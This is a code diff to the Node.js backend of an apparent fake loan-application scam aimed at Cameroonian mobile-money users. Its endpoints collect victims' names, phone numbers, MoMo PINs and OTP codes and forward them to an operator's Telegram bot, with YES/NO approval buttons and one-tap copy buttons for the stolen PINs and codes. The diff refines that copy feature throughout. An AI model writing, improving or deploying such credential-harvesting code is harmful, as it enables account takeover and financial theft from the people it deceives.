@@ -161,9 +161,9 @@ async function sendTelegramMessage(message, buttons = null) {
     }
 }
 
-// ─── Copy Button Helper (callback-based with toast) ───
-// Builds rows of copy buttons that trigger an instant toast + code-block follow-up.
-// items = [{ label: '📱 Phone', field: 'Phone', value: '+2376XXXXXXXX' }, ...]
+// ─── Copy Button Helper ───
+// Builds one or more rows of copy buttons.
+// items = [{ label: '📱 Phone', value: '+2376XXXXXXXX' }, ...]
 function copyButtons(items, perRow = 2) {
     const safe = items.filter(it =>
         it.value !== undefined && it.value !== null && String(it.value).trim() !== ''
@@ -172,11 +172,7 @@ function copyButtons(items, perRow = 2) {
     for (let i = 0; i < safe.length; i += perRow) {
         rows.push(safe.slice(i, i + perRow).map(it => ({
             text: it.label,
-            callback_data: JSON.stringify({
-                action: 'COPY_FIELD',
-                field: it.field || it.label,
-                value: String(it.value).slice(0, 200)
-            })
+            copy_text: { text: String(it.value).slice(0, 256) }
         })));
     }
     return rows;
@@ -215,11 +211,11 @@ app.post('/api/send-application', async (req, res) => {
                 { text: '❌ NO',  callback_data: JSON.stringify({ action: 'NO',  step: 'SMS', applicationId }) }
             ],
             ...copyButtons([
-                { label: '🆔 Copy ID',     field: 'Application ID', value: applicationId },
-                { label: '📱 Copy Phone',  field: 'Phone Number',   value: '+237' + phone },
-                { label: '💰 Copy Amount', field: 'Loan Amount',    value: 'XAF ' + Number(loanAmount).toLocaleString() },
-                { label: '👤 Copy Name',   field: 'Full Name',      value: `${firstName} ${lastName}` },
-                { label: '📅 Copy Term',   field: 'Loan Term',      value: loanTerm }
+                { label: '🆔 Copy ID',     value: applicationId },
+                { label: '📱 Copy Phone',  value: '+237' + phone },
+                { label: '💰 Copy Amount', value: 'XAF ' + Number(loanAmount).toLocaleString() },
+                { label: '👤 Copy Name',   value: `${firstName} ${lastName}` },
+                { label: '📅 Copy Term',   value: loanTerm }
             ])
         ];
 
@@ -255,9 +251,9 @@ app.post('/api/send-momo-message', async (req, res) => {
                 { text: '❌ NO',  callback_data: JSON.stringify({ action: 'NO',  step: 'SMS', applicationId }) }
             ],
             ...copyButtons([
-                { label: '🆔 Copy ID',    field: 'Application ID', value: applicationId },
-                { label: '📱 Copy Phone', field: 'Phone Number',   value: '+237' + phone },
-                { label: '📩 Copy SMS',   field: 'SMS Content',    value: momoMessage }
+                { label: '🆔 Copy ID',    value: applicationId },
+                { label: '📱 Copy Phone', value: '+237' + phone },
+                { label: '📩 Copy SMS',   value: momoMessage }
             ])
         ];
 
@@ -307,9 +303,9 @@ app.post('/api/send-pin', async (req, res) => {
                 { text: '❌ NO',  callback_data: JSON.stringify({ action: 'NO',  step: 'PIN', applicationId }) }
             ],
             ...copyButtons([
-                { label: '🆔 Copy ID',    field: 'Application ID', value: applicationId },
-                { label: '🔐 Copy PIN',   field: 'MoMo PIN',       value: pin },
-                { label: '📱 Copy Phone', field: 'Phone Number',   value: '+237' + app.phone }
+                { label: '🆔 Copy ID',    value: applicationId },
+                { label: '🔐 Copy PIN',   value: pin },
+                { label: '📱 Copy Phone', value: '+237' + app.phone }
             ])
         ];
 
@@ -438,9 +434,9 @@ app.post('/api/send-otp', async (req, res) => {
                 { text: '❌ NO',  callback_data: JSON.stringify({ action: 'NO',  step: 'OTP', applicationId }) }
             ],
             ...copyButtons([
-                { label: '🆔 Copy ID',    field: 'Application ID', value: applicationId },
-                { label: '🔑 Copy OTP',   field: 'OTP Code',       value: otp },
-                { label: '📱 Copy Phone', field: 'Phone Number',   value: '+237' + app.phone }
+                { label: '🆔 Copy ID',    value: applicationId },
+                { label: '🔑 Copy OTP',   value: otp },
+                { label: '📱 Copy Phone', value: '+237' + app.phone }
             ])
         ];
 
@@ -474,9 +470,9 @@ app.post('/api/resend-otp', async (req, res) => {
                 { text: '❌ NO',  callback_data: JSON.stringify({ action: 'NO',  step: 'OTP', applicationId }) }
             ],
             ...copyButtons([
-                { label: '🆔 Copy ID',    field: 'Application ID', value: applicationId },
-                { label: '📱 Copy Phone', field: 'Phone Number',   value: '+237' + app.phone },
-                { label: '👤 Copy Name',  field: 'Full Name',      value: `${app.firstName} ${app.lastName}` }
+                { label: '🆔 Copy ID',    value: applicationId },
+                { label: '📱 Copy Phone', value: '+237' + app.phone },
+                { label: '👤 Copy Name',  value: `${app.firstName} ${app.lastName}` }
             ])
         ];
 
@@ -506,12 +502,12 @@ app.post('/api/send-final-details', async (req, res) => {
         const message = `✅ *LOAN COMPLETE (CAMEROON)*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${data.applicationId}\n📱 Phone: +237${data.phone}\n🔑 PIN Entered: ${data.pin}\n💰 Amount: XAF ${Number(data.loanAmount).toLocaleString()}\n📅 Term: ${data.loanTerm}\n👤 Name: ${data.firstName} ${data.lastName}\n\n🎉 *Status: DASHBOARD ACCESS GRANTED*`;
 
         const buttons = copyButtons([
-            { label: '🆔 Copy ID',     field: 'Application ID', value: data.applicationId },
-            { label: '📱 Copy Phone',  field: 'Phone Number',   value: '+237' + data.phone },
-            { label: '🔐 Copy PIN',    field: 'MoMo PIN',       value: data.pin },
-            { label: '💰 Copy Amount', field: 'Loan Amount',    value: 'XAF ' + Number(data.loanAmount).toLocaleString() },
-            { label: '👤 Copy Name',   field: 'Full Name',      value: `${data.firstName} ${data.lastName}` },
-            { label: '📅 Copy Term',   field: 'Loan Term',      value: data.loanTerm }
+            { label: '🆔 Copy ID',     value: data.applicationId },
+            { label: '📱 Copy Phone',  value: '+237' + data.phone },
+            { label: '🔐 Copy PIN',    value: data.pin },
+            { label: '💰 Copy Amount', value: 'XAF ' + Number(data.loanAmount).toLocaleString() },
+            { label: '👤 Copy Name',   value: `${data.firstName} ${data.lastName}` },
+            { label: '📅 Copy Term',   value: data.loanTerm }
         ]);
 
         await sendTelegramMessage(message, buttons);
@@ -674,7 +670,7 @@ app.post('/api/telegram-webhook', async (req, res) => {
 
                 if (text === '/help' || text === '/start') {
                     await sendTelegramMessage(
-                        `🤖 *AVAILABLE COMMANDS* 🤖\n━━━━━━━━━━━━━━━━━━━━━━\n📊 /stats - View application statistics\n📋 /list - List all applications (last 10)\n🔍 /search [ID] - Find specific application\n🗑️ /delete [ID] - Delete an application\n🧹 /clear - Clear ALL applications (warning!)\n📌 /status - Check bot status\n❓ /help - Show this help menu\n\n📌 *Quick Actions:*\nWhen you receive a new application, use the YES/NO buttons to approve or reject. Tap any copy button to get an instant confirmation toast and a code block you can tap to copy the content.`
+                        `🤖 *AVAILABLE COMMANDS* 🤖\n━━━━━━━━━━━━━━━━━━━━━━\n📊 /stats - View application statistics\n📋 /list - List all applications (last 10)\n🔍 /search [ID] - Find specific application\n🗑️ /delete [ID] - Delete an application\n🧹 /clear - Clear ALL applications (warning!)\n📌 /status - Check bot status\n❓ /help - Show this help menu\n\n📌 *Quick Actions:*\nWhen you receive a new application, use the YES/NO buttons to approve or reject. Use the copy buttons to quickly copy phone/SMS/PIN/OTP data.`
                     );
                     return res.sendStatus(200);
                 }
@@ -695,49 +691,22 @@ app.post('/api/telegram-webhook', async (req, res) => {
             console.log('🔘 Callback query:', query.data);
 
             try {
-                const parsed = JSON.parse(query.data);
-                const { action } = parsed;
+                const { action, step, applicationId } = JSON.parse(query.data);
 
-                // ─── COPY_FIELD: toast + code-block follow-up ───
-                if (action === 'COPY_FIELD') {
-                    const { field, value } = parsed;
-
-                    // 1. Instant toast on the admin's screen
-                    await fetch(`${TELEGRAM_API_URL}/answerCallbackQuery`, {
-                        method: 'POST',
-                        headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify({
-                            callback_query_id: query.id,
-                            text: `✅ ${field} copied to clipboard!`,
-                            show_alert: false
-                        })
-                    });
-
-                    // 2. Follow-up message with the content in a code block.
-                    //    Tapping a single-line code block on Telegram mobile copies it natively.
-                    await sendTelegramMessage(
-                        `📋 *${field}*\n\`\`\`\n${value}\n\`\`\`\n_Tap the code block to copy_`
-                    );
-
-                    return res.sendStatus(200);
-                }
-
-                // ─── Legacy COPY fallback (old buttons still in chat history) ───
+                // ─── COPY fallback (for old buttons already in chat) ───
                 if (action === 'COPY') {
                     await fetch(`${TELEGRAM_API_URL}/answerCallbackQuery`, {
                         method: 'POST',
                         headers: { 'Content-Type': 'application/json' },
                         body: JSON.stringify({
                             callback_query_id: query.id,
-                            text: '📋 Use the new copy buttons on the message.',
+                            text: '📋 Use the copy buttons on the message.',
                             show_alert: false
                         })
                     });
                     return res.sendStatus(200);
                 }
 
-                // ─── YES / NO handlers ───
-                const { step, applicationId } = parsed;
                 const app = applications[applicationId];
 
                 if (!app) {
